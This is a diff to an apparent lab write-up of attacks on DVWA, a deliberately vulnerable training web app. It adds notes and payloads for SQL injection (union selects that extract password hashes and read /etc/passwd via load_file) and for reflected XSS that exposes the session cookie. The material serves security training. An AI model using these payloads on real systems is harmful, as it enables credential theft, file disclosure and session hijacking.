@@ -78,10 +78,21 @@ GET /DVWA/vulnerabilities/csrf/?password_new=123&password_conf=123&change=change
 * This module was also skipped because there was no API key on the server
 ## SQL Injection
 * We can type in numbers to see different users which means we may be able to get more information
-
+* The following results can be used to get different pieces of information
+* This includes all the users, the system hostname, the hashed passwords of users, and the passwd file contents
+### Results
 ```
 a' OR ''=';
 ' union select null,@@hostname #
 ' union select null,concat(first_name,0x0a,password) from users #
 ' union all select load_file('/etc/passwd'),null #
+```
+## XSS (Reflected)
+* We can try typing in a basic XSS command such as ("<script> alert("Hacked") </script>")
+* A popup will show with the value set in the alert. We can use this to try to get information from the application
+* Below is a command to get the session cookie from the application
+### Results
+```
+<script> alert("Hacked") </script>
+<script> alert(document.cookie) </script>
 ```
